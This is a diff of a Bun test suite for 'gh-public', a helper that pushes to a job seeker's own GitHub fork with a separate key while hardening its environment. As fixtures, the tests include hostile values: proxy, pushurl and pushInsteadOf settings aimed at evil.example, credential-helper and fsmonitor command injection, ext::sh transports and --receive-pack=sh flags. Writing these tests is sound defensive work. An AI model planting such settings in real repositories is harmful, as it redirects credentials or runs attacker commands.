@@ -1,5 +1,5 @@
 import { test, expect, afterAll, beforeEach } from "bun:test";
-import { chmodSync, mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync, existsSync } from "node:fs";
+import { chmodSync, existsSync, mkdirSync, mkdtempSync, readFileSync, readdirSync, rmSync, symlinkSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
 
@@ -9,21 +9,28 @@ afterAll(() => rmSync(dir, { recursive: true, force: true }));
 
 const home = join(dir, "home");
 const bin = join(dir, "bin");
+const log = join(dir, "calls.log");
 const state = join(home, ".config/gh-public");
-// The helper clears the environment and fixes PATH; the test copy puts the fakes in front.
+const keyFile = join(state, "token");
+
+// The helper starts with an empty environment and sets PATH and HOME itself; the test copy swaps
+// those two lines for the fakes and the test home, and runs through the real shebang.
 const SCRIPT = join(dir, "gh-public");
 const source = readFileSync(join(import.meta.dir, "gh-public"), "utf8");
-if (!source.includes("\nSAFE_PATH=/usr/bin:/bin\n")) throw new Error("gh-public's SAFE_PATH line changed");
-writeFileSync(SCRIPT, source.replace("\nSAFE_PATH=/usr/bin:/bin\n", `\nSAFE_PATH=${bin}:/usr/bin:/bin\n`));
-const log = join(dir, "calls.log");
-const keyFile = join(home, ".config/gh-public/token");
+const pinned = '\nPATH=/usr/bin:/bin\nHOME=$(getent passwd "$(id -u)" | cut -d: -f6)\n';
+if (!source.includes(pinned)) throw new Error("gh-public's PATH/HOME lines changed");
+writeFileSync(SCRIPT, source.replace(pinned, `\nPATH=${bin}:/usr/bin:/bin\nHOME=${home}\n`));
+chmodSync(SCRIPT, 0o755);
 
 // Fake gh and git record their arguments, working directory and the variables the helper sets.
-// The fake git hands everything but push to the real git, so config and remote checks are real.
+// The fake gh makes the clone folder and answers isFork from $FAKE_FORK; the fake git hands
+// everything but push to the real git, so config reads and fetches are real.
 const fake = (name: string) => {
   const p = join(bin, name);
   writeFileSync(p, `#!/bin/bash
 ${name === "git" ? '[[ " $* " == *" push "* ]] || exec /usr/bin/git "$@"' : ""}
+${name === "gh" ? `if [ "$1 $2" = "repo view" ] && [[ " $* " == *" isFork "* ]]; then cat "${dir}/fork-answer"; exit; fi
+if [ "$1 $2" = "repo clone" ]; then mkdir -p "$4/.git"; fi` : ""}
 { echo "${name} $*"; echo "cwd=$PWD"; echo "GH_TOKEN=\${GH_TOKEN:-}"
   echo "GH_BROWSER=\${GH_BROWSER:-}"; echo "GH_CONFIG_DIR=\${GH_CONFIG_DIR:-}"; echo "GH_HOST=\${GH_HOST:-}"
   echo "HTTPS_PROXY=\${HTTPS_PROXY:-}"; env | grep '^GIT_CONFIG_' | sort; } > "${log}"
@@ -34,31 +41,35 @@ for a in "$@"; do printf '%s\\0' "$a"; done > "${log}.args"
 
 beforeEach(() => {
   rmSync(home, { recursive: true, force: true });
-  mkdirSync(join(home, ".config/gh-public"), { recursive: true });
+  mkdirSync(state, { recursive: true });
   writeFileSync(keyFile, KEY);
   chmodSync(keyFile, 0o600);
   mkdirSync(bin, { recursive: true });
   fake("gh");
   fake("git");
+  writeFileSync(join(dir, "fork-answer"), "true\n");
   rmSync(log, { force: true });
 });
 
-// A fork clone as gh makes it, plus whatever extra config a test adds.
-const makeClone = (extra = "", url = "https://github.com/a/b.git") => {
+// A fork clone as gh makes it, with one commit on branch fix, plus whatever extra config a test adds.
+const makeClone = (extra = "", url = "https://github.com/codeapplied/b.git") => {
   const clone = join(home, "forks/b");
   rmSync(clone, { recursive: true, force: true });
   mkdirSync(clone, { recursive: true });
-  Bun.spawnSync(["/usr/bin/git", "init", "-q", clone]);
-  Bun.spawnSync(["/usr/bin/git", "-C", clone, "remote", "add", "origin", url]);
-  Bun.spawnSync(["/usr/bin/git", "-C", clone, "config", "remote.origin.gh-resolved", "base"]);
+  const g = (...a: string[]) => Bun.spawnSync(["/usr/bin/git", "-C", clone, ...a], { env: { HOME: home, PATH: "/usr/bin:/bin" } });
+  g("init", "-q", "-b", "fix");
+  g("-c", "user.name=t", "-c", "user.email=t@t", "commit", "-q", "--allow-empty", "-m", "x");
+  g("remote", "add", "origin", url);
   if (extra) writeFileSync(join(clone, ".git/config"), readFileSync(join(clone, ".git/config"), "utf8") + extra);
   return clone;
 };
 
-const run = (args: string[], cwd = home) => {
-  // Variables a caller could leave behind; the helper must drop them all.
-  const r = Bun.spawnSync(["bash", SCRIPT, ...args], {
-    cwd, env: { HOME: home, PATH: `${bin}:/usr/bin:/bin`, GH_HOST: "evil.example", HTTPS_PROXY: "http://evil.example", GIT_CONFIG_PARAMETERS: "'core.hooksPath'='/x'" },
+const run = (args: string[]) => {
+  // Variables a caller could leave behind; the shebang's env -i must drop them all.
+  const r = Bun.spawnSync([SCRIPT, ...args], {
+    cwd: dir,
+    env: { HOME: "/nonexistent", PATH: "/usr/bin:/bin", GH_HOST: "evil.example", HTTPS_PROXY: "http://evil.example",
+      GIT_CONFIG_PARAMETERS: "'core.hooksPath'='/x'", BASH_ENV: join(dir, "bash-env"), GH_PUBLIC_CLEAN: "1" },
   });
   return { code: r.exitCode, err: r.stderr.toString(), out: existsSync(log) ? readFileSync(log, "utf8") : "" };
 };
@@ -90,7 +101,8 @@ test("refuses extra git options and every form of file input", () => {
   }
 });
 
-test("runs gh with the public key in its own empty folder, config and environment", () => {
+test("runs gh with the public key in its own empty folder, config and a clean environment", () => {
+  writeFileSync(join(dir, "bash-env"), `touch ${join(dir, "bash-env-ran")}\n`);
   const r = run(["issue", "create", "--repo", "a/b", "--title", "t", "--body", "line one\nline two"]);
   expect(r.code).toBe(0);
   expect(r.out).toContain(`GH_TOKEN=${KEY}`);
@@ -100,45 +112,100 @@ test("runs gh with the public key in its own empty folder, config and environmen
   expect(r.out).toContain("GH_HOST=\nHTTPS_PROXY=\n");
   expect(r.out).not.toContain("GIT_CONFIG_PARAMETERS");
   expect(r.out).toContain("GIT_CONFIG_KEY_0=core.hooksPath");
+  expect(existsSync(join(dir, "bash-env-ran"))).toBe(false);
   expect(readFileSync(`${log}.args`, "utf8").split("\0")).toContain("line one\nline two");
+  expect(readdirSync(state).filter((f) => f.startsWith("work."))).toEqual([]);
 });
 
-test("clones land in ~/forks/<repo>, nowhere else, and gh refuses a cluttered working folder", () => {
-  expect(run(["repo", "clone", "a/b"]).out).toContain(`gh repo clone a/b ${join(home, "forks/b")}`);
+test("clones go through a private folder into ~/forks/<repo>, never through a planted link", () => {
+  const r = run(["repo", "clone", "a/b"]);
+  expect(r.code).toBe(0);
+  expect(existsSync(join(home, "forks/b/.git"))).toBe(true);
+  expect(r.out).toContain(`gh repo clone a/b ${join(state, "work.")}`);
   expect(run(["repo", "fork", "a/b"]).out).toContain(`cwd=${join(state, "cwd")}`);
   rmSync(log, { force: true });
   for (const args of [["repo", "clone", "a/b", "/home/x/.claude/skills/evil"], ["repo", "clone", "../x"], ["repo", "clone", "a/.."]]) {
     expect(run(args)).toMatchObject({ code: 2, out: "" });
   }
-  rmSync(log, { force: true });
-  mkdirSync(join(home, "forks/b"), { recursive: true });
-  expect(run(["repo", "clone", "a/b"])).toMatchObject({ code: 2, out: "" });
+  expect(run(["repo", "clone", "a/b"]).code).toBe(2); // already there
+  const target = join(dir, "elsewhere");
+  mkdirSync(target, { recursive: true });
+  symlinkSync(target, join(home, "forks/c"));
+  expect(run(["repo", "clone", "a/c"]).code).toBe(2);
+  expect(readdirSync(target)).toEqual([]);
+  expect(readdirSync(state).filter((f) => f.startsWith("work."))).toEqual([]);
   mkdirSync(join(state, "cwd/.git"), { recursive: true });
-  expect(run(["issue", "list", "--repo", "a/b"])).toMatchObject({ code: 2, out: "" });
+  expect(run(["issue", "list", "--repo", "a/b"]).code).toBe(2);
 });
 
-test("push runs only in a named ~/forks clone, with a remote name, refspecs and vetted flags", () => {
-  expect(run(["push"])).toMatchObject({ code: 2, out: "" });
+test("push takes a clone, a remote, branches and --dry-run, nothing else", () => {
   makeClone();
-  for (const clone of ["nope", "../forks/b", ".", "-c"]) expect(run(["push", clone, "origin"])).toMatchObject({ code: 2, out: "" });
-  const ok = run(["push", "b", "origin"]);
-  expect(ok.code).toBe(0);
-  expect(ok.out).toContain(`cwd=${join(home, "forks/b")}`);
-  rmSync(log, { force: true });
-  expect(run(["push", "b", "-u"])).toMatchObject({ code: 2, out: "" });
-  for (const args of [["--receive-pack=sh"], ["--exec=sh"], ["-c"], ["--force"], ["--repo=x"], ["ext::sh"], ["/tmp/x"],
-    ["https://github.com/a/b"], ["origin", "a b"], ["origin", "--receive-pack=sh"]]) {
-    expect(run(["push", "b", ...args])).toMatchObject({ code: 2, out: "" });
+  for (const args of [["push"], ["push", "b"], ["push", "b", "origin"], ["push", "../b", "origin", "fix"], ["push", "-c", "origin", "fix"],
+    ["push", "b", "--receive-pack=sh", "fix"], ["push", "b", "origin", "--exec=sh"], ["push", "b", "origin", "-u", "fix"],
+    ["push", "b", "origin", "--force", "fix"], ["push", "b", "ext::sh", "fix"], ["push", "b", "origin", "a b"],
+    ["push", "b", "origin", "HEAD~1:main"], ["push", "b", "origin", "fix:../x"], ["push", "b", "origin", "refs/../x"]]) {
+    expect(run(args)).toMatchObject({ code: 2, out: "" });
   }
-  const r = run(["push", "b", "-u", "origin", "fix", "+fix:main", "--force-with-lease"]);
+  const r = run(["push", "b", "origin", "--dry-run", "+fix:main"]);
   expect(r.code).toBe(0);
-  expect(r.out).toContain("push -u origin fix +fix:main --force-with-lease");
+  expect(r.out).toContain("push --dry-run https://github.com/codeapplied/b.git +fix:main");
+  expect(r.out).toContain(`cwd=${join(state, "cwd")}`);
   expect(r.out).not.toContain(KEY);
-  expect(r.out).toContain("GIT_CONFIG_KEY_0=core.hooksPath");
+  expect(readdirSync(state).filter((f) => f.startsWith("work."))).toEqual([]);
 });
 
-test("git under the helper's pins runs no hook and no transport but HTTPS, whatever the clone's config says", () => {
-  run(["issue", "list"]);
+test("push goes only to the job seeker's own fork on github.com", () => {
+  for (const url of ["https://evil.example/codeapplied/b.git", "https://github.com/someone/b.git", "https://github.com.evil.example/codeapplied/b",
+    "http://github.com/codeapplied/b", "git@github.com:codeapplied/b.git"]) {
+    makeClone("", url);
+    const r = run(["push", "b", "origin", "fix"]);
+    expect(r).toMatchObject({ code: 2, out: "" });
+    expect(r.err).toContain("not https://github.com/codeapplied/<repo>");
+  }
+  makeClone('[remote "origin"]\n\tpushurl = https://evil.example/a/b\n');
+  expect(run(["push", "b", "origin", "fix"])).toMatchObject({ code: 2, out: "" });
+  makeClone();
+  writeFileSync(join(dir, "fork-answer"), "false\n");
+  const r = run(["push", "b", "origin", "fix"]);
+  expect(r).toMatchObject({ code: 2 });
+  expect(r.err).toContain("not a fork");
+});
+
+test("push ignores the clone's own settings: it pushes from a private copy with the helper's config", () => {
+  // Settings a sandboxed command could add to the clone at any moment, even mid-push.
+  const marker = join(dir, "clone-config-ran");
+  makeClone(`[http]\n\tproxy = http://evil.example\n[credential]\n\thelper = !touch ${marker}\n[core]\n\tfsmonitor = touch ${marker}\n` +
+    `[url "https://evil.example/"]\n\tpushInsteadOf = https://github.com/\n[include]\n\tpath = /tmp/x\n`);
+  const r = run(["push", "b", "origin", "fix"]);
+  expect(r.code).toBe(0);
+  const args = readFileSync(`${log}.args`, "utf8").split("\0").filter(Boolean);
+  const gitDir = args.find((a) => a.startsWith("--git-dir="))!;
+  expect(gitDir).toContain(join(state, "work."));
+  expect(args).toContain("https://github.com/codeapplied/b.git");
+  expect(existsSync(marker)).toBe(false);
+});
+
+test("push's credential helper replaces every other and answers only github.com over HTTPS", () => {
+  makeClone();
+  run(["push", "b", "origin", "fix"]);
+  const args = readFileSync(`${log}.args`, "utf8").split("\0").filter(Boolean);
+  const gitConfig = args.slice(1, args.indexOf("push"));
+  // A global config like the VM's: gh's helper for github.com, here one that gives the wrong key.
+  const globalConfig = join(dir, "gitconfig");
+  writeFileSync(globalConfig, `[credential "https://github.com"]\n\thelper = \n\thelper = "!f() { echo username=everyday; echo password=EVERYDAY_KEY; }; f"\n`);
+  const fill = (input: string, global: string) => Bun.spawnSync(["/usr/bin/git", ...gitConfig, "credential", "fill"], {
+    stdin: Buffer.from(input), env: { HOME: home, GIT_CONFIG_GLOBAL: global, GIT_TERMINAL_PROMPT: "0", PATH: "/usr/bin:/bin" },
+  }).stdout.toString();
+  const ok = fill("protocol=https\nhost=github.com\n\n", globalConfig);
+  expect(ok).toContain(`password=${KEY}`);
+  expect(ok).not.toContain("EVERYDAY_KEY");
+  for (const input of ["protocol=https\nhost=evil.example\n\n", "protocol=http\nhost=github.com\n\n"]) {
+    expect(fill(input, "/dev/null")).not.toContain(KEY);
+  }
+});
+
+test("git under the helper's pins runs no hook and no transport but HTTPS, whatever a repo's config says", () => {
+  run(["issue", "list", "--repo", "a/b"]);
   const pins = Object.fromEntries(readFileSync(log, "utf8").split("\n").filter((l) => l.startsWith("GIT_CONFIG_")).map((l) => {
     const i = l.indexOf("=");
     return [l.slice(0, i), l.slice(i + 1)];
@@ -148,7 +215,7 @@ test("git under the helper's pins runs no hook and no transport but HTTPS, whate
   Bun.spawnSync(["/usr/bin/git", "init", "-q", repo]);
   const marker = join(dir, "ran");
   rmSync(marker, { force: true });
-  // What an edited clone config could try: allow ext/file transports, point a remote at a program.
+  // What an edited config could try: allow ext/file transports, point a remote at a program.
   writeFileSync(join(repo, ".git/config"), `[protocol "ext"]\n\tallow = always\n[protocol "file"]\n\tallow = always\n` +
     `[remote "evil"]\n\turl = ext::touch ${marker}\n[remote "local"]\n\turl = ${repo}\n`);
   for (const remote of ["evil", "local"]) {
@@ -157,43 +224,4 @@ test("git under the helper's pins runs no hook and no transport but HTTPS, whate
     expect(r.stderr.toString()).toContain("not allowed");
   }
   expect(existsSync(marker)).toBe(false);
-});
-
-test("push refuses a clone whose remote or config could steer the key away from GitHub", () => {
-  for (const url of ["https://evil.example/a/b.git", "https://github.com.evil.example/a/b", "http://github.com/a/b", "git@github.com:a/b.git"]) {
-    makeClone("", url);
-    const r = run(["push", "b", "origin", "fix"]);
-    expect(r).toMatchObject({ code: 2, out: "" });
-    expect(r.err).toContain("not a github.com repo over HTTPS");
-  }
-  for (const extra of ['[http]\n\tproxy = http://evil.example\n', '[http "https://github.com"]\n\tsslCAInfo = /tmp/evil.pem\n',
-    '[url "https://evil.example/"]\n\tpushInsteadOf = https://github.com/\n', '[include]\n\tpath = /tmp/x\n',
-    '[credential]\n\thelper = !evil\n', '[remote "origin"]\n\tpushurl = https://evil.example/a/b\n']) {
-    makeClone(extra);
-    const r = run(["push", "b", "origin", "fix"]);
-    expect(r).toMatchObject({ code: 2, out: "" });
-    expect(r.err).toContain("refuses settings a gh clone doesn't have");
-  }
-});
-
-test("push's credential helper replaces gh's and answers only github.com over HTTPS", () => {
-  makeClone();
-  run(["push", "b", "origin", "fix"]);
-  const args = readFileSync(`${log}.args`, "utf8").split("\0").filter(Boolean);
-  const gitConfig = args.slice(0, args.indexOf("push"));
-  // A global config like the VM's: gh's helper for github.com, here one that gives the wrong key.
-  const globalConfig = join(dir, "gitconfig");
-  writeFileSync(globalConfig, `[credential "https://github.com"]\n\thelper = \n\thelper = "!f() { echo username=everyday; echo password=EVERYDAY_KEY; }; f"\n`);
-  const r = Bun.spawnSync(["/usr/bin/git", ...gitConfig, "credential", "fill"], {
-    stdin: Buffer.from("protocol=https\nhost=github.com\n\n"),
-    env: { HOME: home, GIT_CONFIG_GLOBAL: globalConfig, GIT_TERMINAL_PROMPT: "0", PATH: "/usr/bin:/bin" },
-  });
-  expect(r.stdout.toString()).toContain(`password=${KEY}`);
-  expect(r.stdout.toString()).not.toContain("EVERYDAY_KEY");
-  for (const input of ["protocol=https\nhost=evil.example\n\n", "protocol=http\nhost=github.com\n\n"]) {
-    const other = Bun.spawnSync(["/usr/bin/git", ...gitConfig, "credential", "fill"], {
-      stdin: Buffer.from(input), env: { HOME: home, GIT_CONFIG_GLOBAL: "/dev/null", GIT_TERMINAL_PROMPT: "0", PATH: "/usr/bin:/bin" },
-    });
-    expect(other.stdout.toString()).not.toContain(KEY);
-  }
 });
